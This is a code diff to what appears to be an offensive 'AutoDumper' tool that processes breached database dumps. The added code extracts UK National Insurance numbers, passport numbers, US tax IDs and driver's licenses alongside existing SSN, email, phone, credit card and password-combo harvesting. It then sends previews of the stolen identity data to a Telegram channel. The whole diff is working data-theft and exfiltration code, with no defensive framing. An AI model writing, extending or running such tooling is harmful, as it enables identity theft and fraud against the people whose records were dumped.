@@ -59,6 +59,10 @@ class ParsedDumpData:
     emails: Set[str] = field(default_factory=set)
     phones: Set[str] = field(default_factory=set)
     ssns: Set[str] = field(default_factory=set)
+    ninos: Set[str] = field(default_factory=set)           # UK National Insurance Numbers
+    passports: Set[str] = field(default_factory=set)       # Passport numbers
+    eins: Set[str] = field(default_factory=set)            # US EINs / Tax IDs
+    drivers_licenses: Set[str] = field(default_factory=set)  # Driver's licenses
     
     # Password analysis
     hashes: List[Dict] = field(default_factory=list)         # {hash, type, col, table}
@@ -767,6 +771,21 @@ class AutoDumper:
                         if len(digits) == 9 and not digits.startswith('000') and digits[3:5] != '00':
                             parsed.ssns.add(ssn)
 
+                    # Additional PII — NINOs, passports, EINs, driver's licenses
+                    for nino in NINO_PATTERN.findall(val_str):
+                        parsed.ninos.add(nino.upper())
+                    for ein in EIN_PATTERN.findall(val_str):
+                        parsed.eins.add(ein)
+                    # Only extract passport/DL from columns that suggest identity docs
+                    id_cols = {'passport', 'passport_number', 'passport_no', 'travel_doc',
+                               'license', 'licence', 'dl_number', 'drivers_license',
+                               'driver_license', 'id_number', 'national_id', 'gov_id'}
+                    if col_lower in id_cols or any(kw in col_lower for kw in ('passport', 'license', 'licence', 'dl_', 'id_doc')):
+                        for pp in PASSPORT_PATTERN.findall(val_str):
+                            parsed.passports.add(pp)
+                        for dl in DRIVERS_LICENSE_PATTERN.findall(val_str):
+                            parsed.drivers_licenses.add(dl)
+
                     # Credit card scan — check every cell value against card patterns
                     for cc_pattern, cc_network in ALL_CC_PATTERNS:
                         for cc_match in cc_pattern.finditer(val_str):
@@ -979,7 +998,7 @@ class AutoDumper:
             generated["hashes"] = hash_path
         
         # PII summary
-        if parsed.emails or parsed.phones or parsed.ssns:
+        if parsed.emails or parsed.phones or parsed.ssns or parsed.ninos or parsed.passports or parsed.eins or parsed.drivers_licenses:
             pii_path = f"{base}_pii.json"
             with open(pii_path, 'w') as f:
                 json.dump({
@@ -987,10 +1006,18 @@ class AutoDumper:
                     "emails": sorted(parsed.emails),
                     "phones": sorted(parsed.phones),
                     "ssns": sorted(parsed.ssns),
+                    "ninos": sorted(parsed.ninos),
+                    "passports": sorted(parsed.passports),
+                    "eins": sorted(parsed.eins),
+                    "drivers_licenses": sorted(parsed.drivers_licenses),
                     "counts": {
                         "emails": len(parsed.emails),
                         "phones": len(parsed.phones),
                         "ssns": len(parsed.ssns),
+                        "ninos": len(parsed.ninos),
+                        "passports": len(parsed.passports),
+                        "eins": len(parsed.eins),
+                        "drivers_licenses": len(parsed.drivers_licenses),
                     }
                 }, f, indent=2)
             generated["pii"] = pii_path
@@ -1036,6 +1063,14 @@ class AutoDumper:
             lines.append(f"📱 <b>{len(parsed.phones)} PHONE NUMBERS</b>")
         if parsed.ssns:
             lines.append(f"🆔 <b>{len(parsed.ssns)} SSNs</b>")
+        if parsed.ninos:
+            lines.append(f"🇬🇧 <b>{len(parsed.ninos)} UK NINOs</b>")
+        if parsed.passports:
+            lines.append(f"🛂 <b>{len(parsed.passports)} PASSPORT NUMBERS</b>")
+        if parsed.eins:
+            lines.append(f"🏢 <b>{len(parsed.eins)} EINs/TAX IDs</b>")
+        if parsed.drivers_licenses:
+            lines.append(f"🪪 <b>{len(parsed.drivers_licenses)} DRIVER'S LICENSES</b>")
         if parsed.combos_user_pass or parsed.combos_email_pass:
             lines.append(f"📝 <b>COMBOS:</b> {len(parsed.combos_user_pass)} user:pass, "
                         f"{len(parsed.combos_email_pass)} email:pass")
@@ -1092,7 +1127,58 @@ class AutoDumper:
                 + (f"\n... +{len(parsed.combos_email_pass) - 20} more" 
                    if len(parsed.combos_email_pass) > 20 else "")
             )
-        
+
+        # ── Send detailed PII report (high-value identity data) ──
+        pii_sections = []
+        if parsed.ssns:
+            ssn_preview = sorted(parsed.ssns)[:15]
+            pii_sections.append(
+                f"🆔 <b>SSNs ({len(parsed.ssns)})</b>\n"
+                + "\n".join(f"  <code>{s}</code>" for s in ssn_preview)
+                + (f"\n  ... +{len(parsed.ssns) - 15} more" if len(parsed.ssns) > 15 else "")
+            )
+        if parsed.ninos:
+            nino_preview = sorted(parsed.ninos)[:10]
+            pii_sections.append(
+                f"🇬🇧 <b>UK NINOs ({len(parsed.ninos)})</b>\n"
+                + "\n".join(f"  <code>{n}</code>" for n in nino_preview)
+            )
+        if parsed.passports:
+            pp_preview = sorted(parsed.passports)[:10]
+            pii_sections.append(
+                f"🛂 <b>PASSPORTS ({len(parsed.passports)})</b>\n"
+                + "\n".join(f"  <code>{p}</code>" for p in pp_preview)
+            )
+        if parsed.eins:
+            ein_preview = sorted(parsed.eins)[:10]
+            pii_sections.append(
+                f"🏢 <b>EINs/TAX IDs ({len(parsed.eins)})</b>\n"
+                + "\n".join(f"  <code>{e}</code>" for e in ein_preview)
+            )
+        if parsed.drivers_licenses:
+            dl_preview = sorted(parsed.drivers_licenses)[:10]
+            pii_sections.append(
+                f"🪪 <b>DRIVER'S LICENSES ({len(parsed.drivers_licenses)})</b>\n"
+                + "\n".join(f"  <code>{d}</code>" for d in dl_preview)
+            )
+        if parsed.phones:
+            phone_preview = sorted(parsed.phones)[:15]
+            pii_sections.append(
+                f"📱 <b>PHONES ({len(parsed.phones)})</b>\n"
+                + "\n".join(f"  <code>{p}</code>" for p in phone_preview)
+                + (f"\n  ... +{len(parsed.phones) - 15} more" if len(parsed.phones) > 15 else "")
+            )
+        if parsed.emails:
+            email_preview = sorted(parsed.emails)[:15]
+            pii_sections.append(
+                f"📧 <b>EMAILS ({len(parsed.emails)})</b>\n"
+                + "\n".join(f"  <code>{e}</code>" for e in email_preview)
+                + (f"\n  ... +{len(parsed.emails) - 15} more" if len(parsed.emails) > 15 else "")
+            )
+        if pii_sections:
+            pii_msg = "👤 <b>PII DATA EXTRACTED</b>\n\n" + "\n\n".join(pii_sections)
+            await self.reporter._send_long_message(pii_msg)
+
         # ── Send dump files as documents ──
         await self._send_files_to_telegram(parsed)
 
